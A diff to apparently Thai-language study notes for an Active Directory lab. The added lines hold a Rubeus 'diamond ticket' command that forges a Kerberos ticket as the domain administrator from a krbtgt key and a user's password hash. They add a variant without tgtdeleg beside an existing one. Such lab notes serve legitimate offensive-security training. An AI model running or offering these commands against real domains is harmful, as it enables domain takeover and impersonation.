@@ -33,6 +33,11 @@ C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args diamond /krbkey:154cb6
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args diamond /krbkey:4e9815869d2090ccfca61c1fe0d23986 /tgtdeleg /enctype:rc4 /ticketuser:administrator /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /ticketuserid:500 /groups:512 /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
 ```
 
+**ไม่ใช้ rgrdeleg**
+```powershell
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args diamond /krbkey:154cb6624b1d859f7080a6615adc488f09f92843879b3d914cbcb5a8c3cda848 /user:student668 /rc4:657f2a7b75984bddca2beb88fc8f8bbe /enctype:aes /ticketuser:administrator /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /ticketuserid:500 /groups:512 /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
+```
+
 วิธีที่ 2: **ใช้ username + password ตรงๆ** (กรณีรู้ credential)
 
 ```powershell
